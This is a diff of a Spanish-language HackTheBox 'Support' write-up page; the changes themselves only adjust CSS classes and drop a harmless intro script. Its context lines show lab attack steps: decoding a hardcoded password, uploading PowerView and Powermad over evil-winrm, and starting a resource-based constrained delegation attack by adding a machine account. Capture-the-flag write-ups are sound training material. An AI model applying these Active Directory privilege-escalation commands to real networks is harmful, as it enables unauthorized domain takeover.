@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -262,7 +261,7 @@ Physical Size = 277499
 <a href="/hackthebox/support/3.png" target="_blank"><div><p><img src="/hackthebox/support/3.png"></p></div></a>
 
 <p class="plain-text">En python podemos crear un script donde definimos ambas variables y realizamos la operación que hace la función <code class="language-plaintext highlighter-rouge">getPassword</code> en el archivo exe</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="c1">#!/usr/bin/python3
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight"><code><span class="c1">#!/usr/bin/python3
 </span><span class="kn">import</span> <span class="p">base64</span>
 
 <span class="p">enc_password</span> <span class="o">=</span> <span class="k">b</span><span class="s">"0Nv32PTwgYjzg9/8j5TbmvPd3e7WhtWWyuPsyO76/Y+U193E"</span>  
@@ -349,7 +348,7 @@ PS C:\Users\support\Documents></span>
 <a href="/hackthebox/support/6.png" target="_blank"><div><p><img src="/hackthebox/support/6.png"></p></div></a>
 
 <p class="plain-text">Para explotar este privilegios necesitamos comandos especiales asi que subimos los módulos <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1">PowerView.ps1</a> y <a href="https://github.com/Kevin-Robertson/Powermad/blob/master/Powermad.ps1">Powermad.ps1</a>, en este caso para subirlos podemos aprovechar la función <code class="language-plaintext highlighter-rouge">upload</code> que nos ofrece evil-winrm</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\support\Documents> </span><span class="am">upload </span><span class="p">PowerView.ps1
 </span><span class="az">
 Info: Uploading PowerView.ps1 to C:\Users\support\Documents\PowerView.ps1  
@@ -370,21 +369,21 @@ PS C:\Users\support\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora para tener acceso a sus funciones los importamos con <code class="language-plaintext highlighter-rouge">Import-Module</code><p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\support\Documents> </span><span class="am">Import-Module</span><span class="p"> .\PowerView.ps1  
 PS C:\Users\support\Documents> </span><span class="am">Import-Module</span><span class="p"> .\Powermad.ps1
 PS C:\Users\support\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora simplemente seguiremos los pasos que nos indica bloodhound usando los comandos que nos proporciona, iniciamos creando una nueva cuenta de máquina<p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\support\Documents> </span><span class="am">New-MachineAccount </span><span class="c1">-MachineAccount </span><span class="p">attackersystem </span><span class="c1">-Password </span><span class="p">$(</span><span class="am">ConvertTo-SecureString </span><span class="az">'123456' </span><span class="c1">-AsPlainText -Force</span><span class="p">)  
 [+] Machine account attackersystem added
 PS C:\Users\support\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya creada seguimos ejecutando los comandos que nos proporciona bloodhound<p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\support\Documents> </span><span class="ve">$ComputerSid </span><span class="c1">= </span><span class="am">Get-DomainComputer </span><span class="p">attackersystem </span><span class="c1">-Properties </span><span class="p">objectsid | </span><span class="am">Select </span><span class="c1">-Expand </span><span class="p">objectsid
 PS C:\Users\support\Documents> </span><span class="ve">$SD </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">Security.AccessControl.RawSecurityDescriptor </span><span class="c1">-ArgumentList </span><span class="az">"O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;</span><span class="p">$(</span><span class="ve">$ComputerSid</span><span class="p">)</span><span class="az">)"</span><span class="p">  
 PS C:\Users\support\Documents> </span><span class="ve">$SDBytes </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">byte[] (</span><span class="ve">$SD</span><span class="p">.BinaryLength)
